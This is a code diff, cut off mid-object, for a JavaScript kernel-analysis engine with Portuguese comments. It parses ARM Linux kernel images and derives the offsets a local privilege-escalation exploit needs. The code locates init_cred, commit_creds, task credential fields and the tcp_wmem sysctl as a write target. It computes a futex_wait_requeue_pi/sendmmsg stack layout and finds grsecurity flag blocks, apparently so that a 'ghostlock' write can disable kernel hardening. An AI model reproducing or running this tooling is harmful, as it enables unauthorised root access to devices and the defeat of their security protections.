@@ -35,6 +35,17 @@ const OFFSET_FIELDS_V1 = [
 ];
 const OFFSET_FIELDS_V2 = ['ghost_buf', 'init_task', 'init_fs', 'init_nsproxy', 'panic_on_oops'];
 const OFFSET_FIELDS = [...OFFSET_FIELDS_V1, ...OFFSET_FIELDS_V2];
+const OFFSET_FIELDS_V3 = [
+  '_stext', 'init_cred', 'tcp_wmem_data', 'tcp_wmem_orig', '__per_cpu_offset', 'runqueues',
+  'rq_curr', 'rq_idle', 'task_fs', 'task_nsproxy', 'task_real_cred', 'task_cred',
+  'init_task', 'init_fs', 'init_nsproxy', 'page_offset', 'task_size', 'thread_size',
+  'plist_iov', 'plist_addr_off', 'plist_namelen',
+];
+const TARGET_OFFSET_FIELDS_V3 = [
+  '_stext', 'init_cred', 'tcp_wmem_data', 'tcp_wmem_orig', '__per_cpu_offset', 'runqueues',
+  'rq_curr', 'rq_idle', 'task_fs', 'task_nsproxy', 'task_real_cred', 'task_cred',
+  'init_task', 'init_fs', 'init_nsproxy', 'page_offset', 'task_size', 'thread_size',
+];
 
 const _analysisCache = {};
 let _capstoneMod = null;
@@ -94,9 +105,39 @@ export async function initKernelEngine({ wasmBinary = null, wasmUrl = null, fetc
   catch (e) { _capstonePromise = null; throw e; }
 }
 
-// ---------------- kallsyms embutido (Linux 4.9 ARM, base-relative) ----------------
+// ---------------- kallsyms embutido (4.9+ base-relative e 3.x absoluto) ----------------
 export function kallsymsRelBaseOk(v) { return v >= 0x80000000 && v < 0xf0000000; }
 export function credLiteralOk(v) { return v >= 0x80000000 && v < 0xf1000000; }
+function extractAbsoluteAddrs(raw, nsOff, num, names) {
+  if (!(num > 0) || num > Math.floor(raw.length / 4)) return null;
+  const stextNames = new Set(names.slice(0, 8).map((nm) => nm.slice(1)).filter((n) => ['_stext', 'stext', '_text', 'text'].includes(n)));
+  const found = [];
+  for (let pad = 0; pad < 64; pad += 4) {
+    const arrOff = nsOff - pad - num * 4;
+    if (arrOff < 0 || (arrOff & 3)) continue;
+    const addrs = new Array(num);
+    let prev = -1, ok = true;
+    for (let i = 0; i < num; i++) {
+      const a = u32le(raw, arrOff + 4 * i);
+      if (a < 0x80000000 || a >= 0xf0000000) { ok = false; break; }
+      if (i > 0 && a < prev) { ok = false; break; }
+      addrs[i] = a; prev = a;
+    }
+    if (!ok) continue;
+    if (addrs[num - 1] - addrs[0] > 0x10000000) continue;
+    let stextOk = true;
+    for (let i = 0; i < Math.min(8, names.length); i++) {
+      if (stextNames.has(names[i].slice(1)) && addrs[i] !== addrs[0]) { stextOk = false; break; }
+    }
+    if (!stextOk) continue;
+    if (pad) {
+      for (let p = arrOff + num * 4; p < nsOff; p++) if (raw[p] !== 0) { ok = false; break; }
+      if (!ok) continue;
+    }
+    found.push({ addrs, arrOff, pad });
+  }
+  return found.length === 1 ? found[0] : null;
+}
 export function extractKallsyms(rawInput, log = () => {}) {
   const raw = asBytes(rawInput);
   const N = raw.length;
@@ -212,6 +253,33 @@ export function extractKallsyms(rawInput, log = () => {}) {
   }
   if (!found) throw new Error('kallsyms_num_syms/kallsyms_names nao encontrado');
   const { nsOff, namesStart, num, names } = found;
+  // 1) layout absoluto (Linux 3.x / <=4.5) primeiro
+  const abs = extractAbsoluteAddrs(raw, nsOff, num, names);
+  if (abs) {
+    const { addrs, arrOff, pad } = abs;
+    let base = addrs[0];
+    for (let i = 0; i < names.length; i++) {
+      const nm = names[i].slice(1);
+      if (['_stext', 'stext', '_text'].includes(nm)) { base = addrs[i]; break; }
+    }
+    const syms = {}, types = {};
+    for (let i = 0; i < num; i++) {
+      const nm = names[i], addr = addrs[i];
+      const name = nm.slice(1), typ = nm[0];
+      if (!hasOwn(syms, name)) { syms[name] = addr; types[name] = typ; }
+    }
+    const meta = {
+      format: 'linux-3.0-absolute', layout: 'absolute',
+      token_table_off: hex0(tt), token_index_off: hex0(ti), markers_off: hex0(mstart), markers_count: M,
+      num_syms_off: hex0(nsOff), num_syms: num, names_off: hex0(namesStart),
+      addresses_off: hex0(arrOff), addresses_padding: pad,
+      addresses_first: hex0(addrs[0]), addresses_last: hex0(addrs[num - 1]),
+      non_monotonic: 0, relative_base: null, base: hex0(base),
+    };
+    void log;
+    return { symbols: syms, types, meta, relative_base: null, base, layout: 'absolute' };
+  }
+  // 2) layout base-relative (4.6+/4.9/5.x) - comportamento original
   let rb = null, rbOff = null;
   for (let cand = nsOff - 16; cand < nsOff; cand += 4) {
     if (cand < 0) continue;
@@ -236,12 +304,13 @@ export function extractKallsyms(rawInput, log = () => {}) {
     if (!hasOwn(syms, name)) { syms[name] = addr; types[name] = typ; }
   }
   const meta = {
+    format: 'linux-4.9-relative', layout: 'relative',
     token_table_off: hex0(tt), token_index_off: hex0(ti), markers_off: hex0(mstart), markers_count: M,
     num_syms_off: hex0(nsOff), num_syms: num, names_off: hex0(namesStart), relative_base_off: hex0(rbOff),
-    relative_base: hex0(rb), offsets_off: hex0(arrOff),
+    relative_base: hex0(rb), offsets_off: hex0(arrOff), base: hex0(rb),
   };
   void log;
-  return { symbols: syms, types, meta, relative_base: rb };
+  return { symbols: syms, types, meta, relative_base: rb, base: rb, layout: 'relative' };
 }
 
 function isAlnumLatin1(ch) {
@@ -479,12 +548,15 @@ function bisectRight(arr, x) {
 }
 
 export class KernelAnalyzer {
-  constructor(rawInput, base, syms, symTypes = {}, funcs = null, mod = null, log = () => {}) {
+  constructor(rawInput, base, syms, symTypes = {}, funcs = null, mod = null, log = () => {}, layout = null) {
     this.raw = asBytes(rawInput);
     this.base = base >>> 0;
     this.syms = Object.assign({}, syms);
     this.symTypes = symTypes || {};
     this.log = log;
+    this.layout = layout;
+    this.legacyV3 = layout === 'absolute';
+    this.ctlHandlerOff = null;
     if (!funcs) {
       funcs = Object.entries(this.syms)
         .filter(([k]) => [2, 10, 0].includes(this.symTypes[k] ?? 2))
@@ -493,17 +565,68 @@ export class KernelAnalyzer {
     funcs = funcs.map(([a, n]) => [a >>> 0, n]).sort((a, b) => (a[0] - b[0]) || (a[1] < b[1] ? -1 : a[1] > b[1] ? 1 : 0));
     this.funcs = funcs;
     this.addrs = funcs.map((f) => f[0]);
+    this._symAddrs = new Set(Object.values(this.syms).map((v) => v >>> 0));
     this._regCache = new Map();
     this.mod = mod;
     this.cs = null;
     this.capError = '';
+    this.armMode = false;
+    this.pcBias = 4;
     if (mod) {
       try {
-        this.cs = new mod.Capstone(mod.ARCH_ARM, mod.MODE_THUMB);
-        this.cs.option(mod.OPT_DETAIL, mod.OPT_ON);
+        this.armMode = this._detectArmMode(mod);
+        this.pcBias = this.armMode ? 8 : 4;
+        this.cs = this._makeCs(mod, this.armMode);
       } catch (e) { this.cs = null; this.capError = String(e && e.message ? e.message : e); }
     } else this.capError = 'capstone ausente';
   }
+  _makeCs(mod, armMode) {
+    const cs = new mod.Capstone(mod.ARCH_ARM, armMode ? mod.MODE_ARM : mod.MODE_THUMB);
+    cs.option(mod.OPT_DETAIL, mod.OPT_ON);
+    return cs;
+  }
+  _detectArmMode(mod) {
+    const probes = ['prepare_kernel_cred', 'commit_creds', 'init_idle', 'exit_fs', 'die'].filter((n) => hasOwn(this.syms, n));
+    if (!probes.length) return this.layout === 'absolute';
+    const scores = {};
+    for (const arm of [true, false]) {
+      let score = 0;
+      let cs = null;
+      try {
+        cs = this._makeCs(mod, arm);
+        for (const name of probes) {
+          const va = this.syms[name] >>> 0;
+          const i = bisectRight(this.addrs, va);
+          let nxt = i < this.funcs.length ? this.funcs[i][0] : va + 0x120;
+          const end = Math.min(nxt, va + 0x120);
+          const o = this.vaOff(va);
+          if (o < 0 || end <= va) continue;
+          let insns = [];
+          try { insns = cs.disasm(this.raw.subarray(o, o + (end - va)), va, 0); } catch { insns = []; }
+          for (const ins of insns) {
+            const mn = ins.mnemonic || '';
+            const ops = (ins.detail && Array.isArray(ins.detail.op)) ? ins.detail.op : [];
+            if (mn.startsWith('bl') || (mn.startsWith('b') && !mn.startsWith('bic') && !mn.startsWith('bfc') && !mn.startsWith('bkpt'))) {
+              for (const op of ops) {
+                if (op.type === 2) {
+                  const t = Number(op.imm) >>> 0;
+                  if (this._symAddrs.has(t) && t !== va) score += 5;
+                  else if (mn.startsWith('bl') && t >= this.pageOffset() && t < this.pageOffset() + this.raw.length) score += 1;
+                }
+              }
+            }
+            if (['bl', 'blx', 'bx', 'push', 'pop', 'ldr', 'str', 'mov', 'add', 'sub', 'cmp'].includes(mn)) score += 1;
+          }
+        }
+      } catch { score = -1; }
+      finally { try { if (cs) cs.close(); } catch { /* ignore */ } }
+      scores[arm] = score;
+    }
+    if ((scores[true] || 0) > (scores[false] || 0)) return true;
+    if ((scores[false] || 0) > (scores[true] || 0)) return false;
+    return this.layout === 'absolute';
+  }
+  pageOffset() { return (this.base & ~0x0fffffff) >>> 0; }
   close() { try { if (this.cs) this.cs.close(); } catch { /* ignore */ } this.cs = null; }
   u32(off) { return u32le(this.raw, off); }
   u16(off) { return u16le(this.raw, off); }
@@ -525,27 +648,66 @@ export class KernelAnalyzer {
             const in2 = insns[j];
             if (in2.mnemonic.startsWith('ldr')) {
               const m = this.mem(in2);
-              if (m && m[1] === 0xc) return { idx: j, reg: this.regName(in2.operands[0].reg), shift: null };
+              if (m && m[1] === 0xc) return [j, this.regName(in2.operands[0].reg), null];
             }
           }
         }
       }
     }
+    const keep = new Map();
+    const u32max = 0xffffffff;
     for (let idx = 0; idx < insns.length; idx++) {
       const ins = insns[idx];
-      if (!ins.mnemonic.startsWith('bfc')) continue;
-      const mm = /(r\d+),\s*#0,\s*#(0x[0-9a-fA-F]+|\d+)/.exec(ins.op_str);
-      if (!mm) continue;
-      const reg = mm[1], shift = parseInt(mm[2], 0);
-      for (let j = idx + 1; j < Math.min(idx + 10, insns.length); j++) {
-        const in2 = insns[j];
-        if (in2.mnemonic.startsWith('ldr')) {
-          const m = this.mem(in2);
-          if (m && m[0] === reg && m[1] === 0xc) return { idx: j, reg: this.regName(in2.operands[0].reg), shift };
+      const mn = ins.mnemonic || '';
+      const ops = ins.operands || [];
+      if (!ops.length) continue;
+      if (mn.startsWith('mov') && ops.length >= 2 && ops[0].type === 1) {
+        const dst = this.regName(ops[0].reg);
+        if (ops[1].type === 1) {
+          const src = this.regName(ops[1].reg);
+          if (src === 'sp') keep.set(dst, u32max);
+          else if (keep.has(src)) keep.set(dst, keep.get(src));
+          else keep.delete(dst);
+        } else keep.delete(dst);
+        continue;
+      }
+      if (mn.startsWith('bfc') && ops.length >= 3 && ops[0].type === 1) {
+        const dst = this.regName(ops[0].reg);
+        const lsb = Number(ops[1].imm) | 0;
+        const width = Number(ops[2].imm) | 0;
+        if (lsb === 0 && width >= 8 && width <= 16) keep.set(dst, ((u32max << width) >>> 0));
+        else keep.delete(dst);
+        continue;
+      }
+      if ((mn.startsWith('bic') || mn.startsWith('and')) && ops.length >= 3 && ops[0].type === 1 && ops[1].type === 1) {
+        const dst = this.regName(ops[0].reg);
+        const src = this.regName(ops[1].reg);
+        let imm = null;
+        for (const op of ops.slice(2)) if (op.type === 2) { imm = Number(op.imm) >>> 0; break; }
+        if (imm !== null && keep.has(src)) {
+          const cur = keep.get(src) >>> 0;
+          keep.set(dst, (mn.startsWith('bic') ? (cur & (~imm)) : (cur & imm)) >>> 0);
+        } else keep.delete(dst);
+        continue;
+      }
+      if (mn.startsWith('ldr') && ops[0].type === 1) {
+        const m = this.mem(ins);
+        const dst = this.regName(ops[0].reg);
+        if (m && m[1] === 0xc && keep.has(m[0])) {
+          const k = keep.get(m[0]) >>> 0;
+          let n = 0;
+          while (n < 32 && ((k >>> n) & 1) === 0) n++;
+          const hiOk = n < 32 ? (k >>> n) === (u32max >>> n) : true;
+          if (n >= 8 && n <= 16 && hiOk) return [idx, dst, n];
         }
+        keep.delete(dst);
+        continue;
+      }
+      if (ops[0].type === 1 && !/^(cmp|cmn|tst|teq|push|pop|str|strd|stm|stmdb|stmia|bl)/.test(mn)) {
+        keep.delete(this.regName(ops[0].reg));
       }
     }
-    return { idx: null, reg: null, shift: null };
+    return [null, null, null];
   }
   findStr(s) {
     const pat = typeof s === 'string' ? utf8Encode(s) : asBytes(s);
@@ -604,9 +766,10 @@ export class KernelAnalyzer {
     }));
   }
   lit(ins) {
+    const bias = this.pcBias || 4;
     for (const op of ins.operands || []) {
       if (op.type === 3 && op.mem && op.mem.base === 11) {
-        const ea = ((((ins.address + 4) & ~3) >>> 0) + (op.mem.disp | 0)) >>> 0;
+        const ea = ((((ins.address + bias) & ~3) >>> 0) + (op.mem.disp | 0)) >>> 0;
         const o = this.vaOff(ea);
         if (o >= 0 && o <= this.raw.length - 4) return this.u32(o);
       }
@@ -625,19 +788,189 @@ export class KernelAnalyzer {
   }
   _looksLikeCred(va) {
     const o = this.vaOff(va);
-    if (o < 0 || o > this.raw.length - 0x48) return false;
+    if (o < 0 || o > this.raw.length - 0x4c) return false;
     const usage = this.u32(o);
     if (!(usage > 0 && usage < 100)) return false;
     for (let i = 4; i < 0x24; i += 4) if (this.u32(o + i) !== 0) return false;
     const caps = [];
-    for (let i = 0x30; i < 0x48; i += 4) caps.push(this.u32(o + i));
-    return caps.length === 6 && caps.every((v, idx) => v === [0xffffffff, 0x3f, 0xffffffff, 0x3f, 0xffffffff, 0x3f][idx]);
+    for (let i = 0x30; i < 0x4c; i += 4) caps.push(this.u32(o + i));
+    if (caps.some((v) => v !== 0 && v !== 0xffffffff && v !== 0x3f)) return false;
+    if (caps.filter((v) => v === 0xffffffff).length < 3) return false;
+    const low = caps.filter((v) => v === 0x3f).length;
+    return low === 0 || low === 3;
+  }
+  _ownFrameSize(name) {
+    if (!hasOwn(this.syms, name)) return null;
+    const insns = this.disasm(name, 0x100);
+    if (!insns.length) return null;
+    let total = 0, saw = false;
+    for (let idx = 0; idx < Math.min(insns.length, 12); idx++) {
+      const ins = insns[idx];
+      const mn = ins.mnemonic || '';
+      if (mn.startsWith('push') || mn.startsWith('stmdb') || mn.startsWith('stmfd')) {
+        const mm = /\{([^}]*)\}/.exec(ins.op_str || '');
+        if (mm) {
+          const regs = mm[1].split(',').map((x) => x.trim()).filter(Boolean);
+          let cnt = 0;
+          for (const r of regs) {
+            const rr = /^([a-z0-9]+)-([a-z0-9]+)$/.exec(r);
+            if (rr) {
+              const order = ['r0','r1','r2','r3','r4','r5','r6','r7','r8','r9','r10','r11','r12','sp','lr','pc'];
+              const a = order.indexOf(rr[1]), b = order.indexOf(rr[2]);
+              cnt += (a >= 0 && b >= a) ? (b - a + 1) : 1;
+            } else cnt++;
+          }
+          total += cnt * 4; saw = true;
+        }
+        continue;
+      }
+      if (mn.startsWith('sub') && (ins.op_str || '').includes('sp')) {
+        const regs = ins.operands.filter((op) => op.type === 1).map((op) => this.regName(op.reg));
+        if (regs.length >= 2 && regs[0] === 'sp' && regs[1] === 'sp') {
+          let imm = null;
+          for (const op of ins.operands) if (op.type === 2) { imm = Number(op.imm) >>> 0; break; }
+          if (imm === null) {
+            const mm = /#(0x[0-9a-fA-F]+|\d+)/.exec(ins.op_str || '');
+            if (mm) imm = parseInt(mm[1], 0);
+          }
+          if (imm !== null) { total += imm; saw = true; break; }
+        }
+        continue;
+      }
+      if (mn.startsWith('bl') || (mn.startsWith('b') && !mn.startsWith('bic'))) {
+        if (idx === 0 && (mn === 'b' || mn === 'b.w')) return 0;
+        if (saw) break;
+      }
+    }
+    return saw ? total : 0;
+  }
+  _trackSpRegsUntilCall(insns, targetVa) {
+    const spreg = new Map();
+    for (const ins of insns) {
+      const mn = ins.mnemonic || '';
+      const ops = ins.operands || [];
+      if (!ops.length) continue;
+      if (mn.startsWith('add') && ops.length >= 3 && ops[0].type === 1 && ops[1].type === 1) {
+        const dst = this.regName(ops[0].reg);
+        const src = this.regName(ops[1].reg);
+        if (src === 'sp') {
+          let imm = null;
+          for (const op of ops.slice(2)) if (op.type === 2) { imm = Number(op.imm) >>> 0; break; }
+          if (imm !== null && imm < 0x100000) spreg.set(dst, imm); else spreg.delete(dst);
+        } else spreg.delete(dst);
+      } else if (mn.startsWith('mov') && ops.length >= 2 && ops[0].type === 1) {
+        const dst = this.regName(ops[0].reg);
+        if (ops[1].type === 1) {
+          const src = this.regName(ops[1].reg);
+          if (spreg.has(src)) spreg.set(dst, spreg.get(src)); else spreg.delete(dst);
+        } else spreg.delete(dst);
+      } else if (mn.startsWith('bl') || mn.startsWith('blx')) {
+        const t = this.branchTargets(ins);
+        if (t === targetVa) {
+          const out = {};
+          for (const [k, v] of spreg.entries()) out[k] = v;
+          return out;
+        }
+      } else if (ops[0].type === 1 && !/^(str|stm|cmp|tst|teq|cmn|b|push|pop)/.test(mn)) {
+        const dst = this.regName(ops[0].reg);
+        if (dst !== 'sp') spreg.delete(dst);
+      }
+    }
+    return null;
+  }
+  _derivePlistLayout() {
+    const futexName = Object.keys(this.syms).find((n) => n.startsWith('futex_wait_requeue_pi'));
+    if (!futexName) throw new Error('simbolo futex_wait_requeue_pi ausente');
+    const futexNames = ['sys_futex', 'do_futex', futexName];
+    const futexFrames = {};
+    for (const n of futexNames) {
+      const fs = this._ownFrameSize(n);
+      if (fs === null) throw new Error(`frame de ${n} nao derivado`);
+      futexFrames[n] = fs;
+    }
+    if (!futexNames.every((n) => futexFrames[n] > 0)) throw new Error('frames futex inesperados');
+    const futexTotal = futexNames.reduce((a, n) => a + futexFrames[n], 0);
+    const finVa = hasOwn(this.syms, 'rt_mutex_finish_proxy_lock') ? (this.syms.rt_mutex_finish_proxy_lock >>> 0) : null;
+    if (finVa === null) throw new Error('simbolo rt_mutex_finish_proxy_lock ausente');
+    const futexInsns = this.disasm(futexName, 0x400);
+    const regsAt = this._trackSpRegsUntilCall(futexInsns, finVa);
+    if (!regsAt || !hasOwn(regsAt, 'r2')) throw new Error('rt_waiter (r2 de rt_mutex_finish_proxy_lock) nao derivado');
+    const rtWaiterOff = regsAt.r2;
+    if (!(rtWaiterOff < futexFrames[futexName])) throw new Error('rt_waiter_off fora do frame');
+    const waiterDisp = -futexTotal + rtWaiterOff;
+    const verifyVa = hasOwn(this.syms, 'verify_iovec') ? (this.syms.verify_iovec >>> 0) : null;
+    if (verifyVa === null) throw new Error('simbolo verify_iovec ausente');
+    let sendInnerName = null, iovOff = null, addrOff = null;
+    for (const cand of ['__sys_sendmsg', 'sys_sendmsg']) {
+      if (!hasOwn(this.syms, cand)) continue;
+      const insns = this.disasm(cand, 0x400);
+      const regs = this._trackSpRegsUntilCall(insns, verifyVa);
+      if (regs && hasOwn(regs, 'r1') && hasOwn(regs, 'r2')) {
+        sendInnerName = cand; iovOff = regs.r1; addrOff = regs.r2; break;
+      }
+    }
+    if (!sendInnerName) throw new Error('chamada verify_iovec com iovstack/address nao encontrada');
+    const sendNames = ['sys_sendmmsg', '__sys_sendmmsg', sendInnerName];
+    const sendFrames = {};
+    for (const n of sendNames) {
+      const fs = this._ownFrameSize(n);
+      if (fs === null) throw new Error(`frame de ${n} nao derivado`);
+      sendFrames[n] = fs;
+    }
+    const sendTotal = sendNames.reduce((a, n) => a + sendFrames[n], 0);
+    if (!(sendTotal > 0)) throw new Error('frames sendmmsg inesperados');
+    const iovDisp = -sendTotal + iovOff;
+    const addrDisp = -sendTotal + addrOff;
+    const iovRel = iovDisp - waiterDisp;
+    const addrRel = addrDisp - waiterDisp;
+    if (iovRel >= 0 || ((-iovRel) % 8) !== 0) throw new Error('iovstack rel waiter inesperado');
+    const iovEntries = (-iovRel) / 8;
+    const tbInsns = this.disasm('task_blocks_on_rt_mutex', 0x240);
+    const aliases = new Map([['r0', 'lock'], ['r1', 'waiter'], ['r2', 'task'], ['r3', 'detect']]);
+    let taskOff = null, lockOff = null;
+    for (const ins of tbInsns) {
+      const mn = ins.mnemonic || '';
+      const ops = ins.operands || [];
+      if (!ops.length) continue;
+      if (mn.startsWith('mov') && ops.length >= 2 && ops[0].type === 1 && ops[1].type === 1) {
+        const dst = this.regName(ops[0].reg), src = this.regName(ops[1].reg);
+        if (aliases.has(src)) aliases.set(dst, aliases.get(src)); else aliases.delete(dst);
+      } else if ((mn.startsWith('str') || mn.startsWith('strd')) && ops[0].type === 1) {
+        const m = this.mem(ins);
+        if (m && aliases.get(m[0]) === 'waiter') {
+          const tag = aliases.get(this.regName(ops[0].reg));
+          if (tag === 'task') taskOff = m[1];
+          else if (tag === 'lock') lockOff = m[1];
+        }
+      } else if (ops[0].type === 1 && !/^(cmp|tst|teq|push|pop|str|stm)/.test(mn)) {
+        aliases.delete(this.regName(ops[0].reg));
+      }
+    }
+    if (taskOff === null || lockOff === null || Math.abs(taskOff - lockOff) !== 4) {
+      throw new Error('task/lock offsets do waiter nao derivados');
+    }
+    const waiterTaskOff = Math.min(taskOff, lockOff);
+    const namelen = waiterTaskOff - addrRel;
+    const res = { plist_iov: iovEntries, plist_addr_off: addrRel, plist_namelen: namelen, plist_waiter_task_off: waiterTaskOff };
+    if (res.plist_iov < 0 || res.plist_iov > 8 || res.plist_addr_off < 8 || res.plist_addr_off > 0x10 ||
+        res.plist_namelen < (0x10 - res.plist_addr_off) + 4 || res.plist_addr_off + res.plist_namelen > waiterTaskOff ||
+        0x0c - res.plist_addr_off < 0) {
+      throw new Error(`layout plist derivado fora do schema: ${JSON.stringify(res)}`);
+    }
+    res.evidence = {
+      futex_frames: `sys_futex=0x${futexFrames.sys_futex.toString(16)} do_futex=0x${futexFrames.do_futex.toString(16)} ${futexName}=0x${futexFrames[futexName].toString(16)} (total 0x${futexTotal.toString(16)})`,
+      send_frames: `sys_sendmmsg=0x${sendFrames.sys_sendmmsg.toString(16)} __sys_sendmmsg=0x${sendFrames.__sys_sendmmsg.toString(16)} ${sendInnerName}=0x${sendFrames[sendInnerName].toString(16)} (total 0x${sendTotal.toString(16)})`,
+      rt_waiter_off: `rt_waiter=sp+0x${rtWaiterOff.toString(16)} em ${futexName}; waiter=dispatch-0x${(futexTotal - rtWaiterOff).toString(16)}`,
+      iovstack_off: `iovstack=sp+0x${iovOff.toString(16)}, address=sp+0x${addrOff.toString(16)} em ${sendInnerName}`,
+      relative: `iovstack=waiter0x${iovRel.toString(16)} (iov=${iovEntries}), address=waiter+0x${addrRel.toString(16)}, waiter->task=+0x${waiterTaskOff.toString(16)} -> namelen=${namelen}`,
+    };
+    return res;
   }
   analyze() {
     const offsets = {}, evidence = {}, todos = [], details = {};
     let superroot = null;
     if (!this.cs) {
-      for (const k of OFFSET_FIELDS) offsets[k] = 'TODO';
+      for (const k of (this.legacyV3 ? OFFSET_FIELDS_V3 : OFFSET_FIELDS)) offsets[k] = 'TODO';
       return {
         offsets,
         superroot: { method: 'ghostlock-u32-write', grsec_block: 'TODO', grsec_lock: 'TODO', flags: {}, apply: APPLY_FLAGS.slice() },
@@ -658,75 +991,107 @@ export class KernelAnalyzer {
       if (hasOwn(this.syms, key)) {
         offsets[key] = this.syms[key] >>> 0;
         evidence[key] = `simbolo de funcao '${key}' no kallsyms/ELF: ${hex0(offsets[key])}`;
-      } else markTodo(key, new Error('simbolo ausente no kallsyms'), 'simbolo');
+      } else if (!this.legacyV3) markTodo(key, new Error('simbolo ausente no kallsyms'), 'simbolo');
     }
 
-    // tcp_wmem ctl_table
+    // tcp_wmem ctl_table (proc_handler em +0x14 no 4.9 ou +0x18 no 3.0)
     try {
       const tcpVa = this.findStr('tcp_wmem');
       if (!tcpVa) throw new Error('string tcp_wmem ausente');
-      let tcpEntry = null;
-      for (const h of this.ptrHits(tcpVa)) {
-        if (h + 22 > this.raw.length) continue;
-        const maxlen = this.u32(h + 8);
-        const mode = this.u16(h + 12);
-        const handler = this.u32(h + 20);
-        const hClean = (handler & 0xfffffffe) >>> 0;
-        const a = hasOwn(this.syms, 'proc_dointvec') ? (this.syms.proc_dointvec >>> 0) : null;
-        const b = hasOwn(this.syms, 'proc_dointvec_minmax') ? (this.syms.proc_dointvec_minmax >>> 0) : null;
-        if (maxlen === 12 && mode === 0o644 && (eqAddr(hClean, a) || eqAddr(hClean, b))) { tcpEntry = h; break; }
+      const pHandlers = new Set();
+      for (const nm of ['proc_dointvec', 'proc_dointvec_minmax']) if (hasOwn(this.syms, nm)) pHandlers.add(this.syms[nm] >>> 0);
+      const hits = this.ptrHits(tcpVa).filter((h) => h + 0x24 <= this.raw.length);
+      let tcpEntry = null, tcpHoff = null;
+      for (const hoff of [0x14, 0x18, 0x10, 0x1c]) {
+        const matched = [];
+        for (const h of hits) {
+          const maxlen = this.u32(h + 8);
+          const mode = this.u16(h + 12);
+          const handler = (this.u32(h + hoff) & 0xfffffffe) >>> 0;
+          if (maxlen === 12 && mode === 0o644 && pHandlers.has(handler)) matched.push(h);
+        }
+        if (matched.length) { this.ctlHandlerOff = hoff; tcpEntry = matched[0]; tcpHoff = hoff; break; }
       }
       if (tcpEntry === null) throw new Error('entrada ctl_table tcp_wmem nao encontrada');
       offsets.tcp_wmem_data = (this.base + tcpEntry + 4) >>> 0;
-      evidence.tcp_wmem_data = `ctl_table 'tcp_wmem' @${hex0((this.base + tcpEntry) >>> 0)} (maxlen=12, mode=0644, handler=${hex0(this.u32(tcpEntry + 20))}); campo data (+4) @${hex0(offsets.tcp_wmem_data)}`;
-    } catch (e) { markTodo('tcp_wmem_data', e, 'ctl_table via string tcp_wmem + validacao maxlen/mode/handler'); }
+      evidence.tcp_wmem_data = `ctl_table 'tcp_wmem' @${hex0((this.base + tcpEntry) >>> 0)} (maxlen=12, mode=0644, handler@+0x${tcpHoff.toString(16)}=${hex0(this.u32(tcpEntry + tcpHoff))}); campo data (+4) @${hex0(offsets.tcp_wmem_data)}`;
+      if (this.legacyV3) {
+        const orig = this.u32(tcpEntry + 4);
+        if (orig >= this.pageOffset() && orig < 0xfff00000 && (orig & 3) === 0) {
+          offsets.tcp_wmem_orig = orig;
+          evidence.tcp_wmem_orig = `valor inicial do campo .data da ctl_table 'tcp_wmem' @${hex0((this.base + tcpEntry + 4) >>> 0)} = ${hex0(orig)}`;
+        } else throw new Error(`campo .data de tcp_wmem nao aponta array de kernel: ${hex0(orig)}`);
+      }
+    } catch (e) {
+      markTodo('tcp_wmem_data', e, 'ctl_table via string tcp_wmem + validacao maxlen/mode/handler');
+      if (this.legacyV3) markTodo('tcp_wmem_orig', e, 'valor inicial do campo .data da ctl_table tcp_wmem');
+    }
 
-    // superroot: ctl_table 'grsecurity' -> filho com handler proc_dointvec_secure
+    // superroot: ctl_table 'grsecurity' -> filho (secure 4.9 ou proc_dointvec 3.0/grsec 2.x)
     try {
       const grVa = this.findStr('grsecurity');
       let child = null, grEntry = null;
       for (const h of this.ptrHits(grVa || 0)) {
+        if (h + 0x24 > this.raw.length) continue;
         if (grVa && this.u32(h) === grVa && this.u32(h + 4) === 0 && this.u32(h + 8) === 0) {
           const ch = this.u32(h + 16);
           if (ch >= this.base && ch < this.base + this.raw.length) { child = ch; grEntry = h; break; }
         }
       }
       if (child === null) throw new Error("entrada ctl_table 'grsecurity' com child nao encontrada");
+      const hoff = this.ctlHandlerOff === null ? 0x14 : this.ctlHandlerOff;
       const secure = hasOwn(this.syms, 'proc_dointvec_secure') ? (this.syms.proc_dointvec_secure >>> 0) : undefined;
+      const pHandlers = new Set();
+      for (const nm of ['proc_dointvec', 'proc_dointvec_minmax']) if (hasOwn(this.syms, nm)) pHandlers.add(this.syms[nm] >>> 0);
       const entries = [];
       const offArr = this.vaOff(child);
       for (let i = 0; i < 64; i++) {
         const e = offArr + i * 0x24;
-        if (e + 24 > this.raw.length) break;
+        if (e + 0x24 > this.raw.length) break;
         const pn = this.u32(e), data = this.u32(e + 4), maxlen = this.u32(e + 8);
-        const mode = this.u16(e + 12), handler = this.u32(e + 20);
+        const mode = this.u16(e + 12), handler = this.u32(e + hoff);
         if (pn === 0 && data === 0 && maxlen === 0 && mode === 0 && handler === 0) break;
         entries.push({ name: pn ? this.cstr(pn) : null, data, maxlen, mode, handler, entry: (this.base + e) >>> 0 });
       }
       const isSecureHandler = (e) => secure !== undefined && ((e.handler & 0xfffffffe) >>> 0) === secure;
+      const isPlainHandler = (e) => pHandlers.has((e.handler & 0xfffffffe) >>> 0) || pHandlers.has(e.handler >>> 0);
       const sec = entries.filter((e) => e.name && isSecureHandler(e));
-      if (!sec.length) throw new Error('nenhuma entrada grsec com proc_dointvec_secure');
-      const grsecBlock = Math.min(...sec.map((e) => e.data));
-      const flagEntries = entries.filter((e) => e.name && (isSecureHandler(e) || e.name === 'romount_protect'));
+      let legacyMode = false;
+      let flagEntries;
+      if (sec.length) {
+        flagEntries = entries.filter((e) => e.name && (isSecureHandler(e) || e.name === 'romount_protect'));
+      } else {
+        flagEntries = entries.filter((e) => e.name && !e.name.startsWith('roku_') && isPlainHandler(e));
+        if (!flagEntries.length) throw new Error('nenhuma entrada grsec com proc_dointvec_secure/proc_dointvec');
+        legacyMode = true;
+      }
+      const grsecBlock = Math.min(...flagEntries.map((e) => e.data));
+      if (!(grsecBlock >= this.pageOffset() && grsecBlock < 0xfff00000 && (grsecBlock & 3) === 0)) throw new Error(`grsec_block invalido: ${hex0(grsecBlock)}`);
       const flags = {};
       for (const e of flagEntries) flags[e.name] = e.data - grsecBlock;
       const lockE = entries.find((e) => e.name === 'grsec_lock');
       if (!lockE) throw new Error('grsec_lock ausente na tabela');
       const grsecLock = lockE.data;
+      const applyFlags = APPLY_FLAGS.filter((x) => hasOwn(flags, x));
+      const leftEnabled = LEFT_ENABLED.filter((x) => hasOwn(flags, x));
       superroot = {
-        method: 'ghostlock-u32-write',
+        method: legacyMode ? 'ghostlock-v3-plist-tcp-wmem-zero' : 'ghostlock-u32-write',
         grsec_block: grsecBlock,
         grsec_lock: grsecLock,
-        apply: APPLY_FLAGS.slice(),
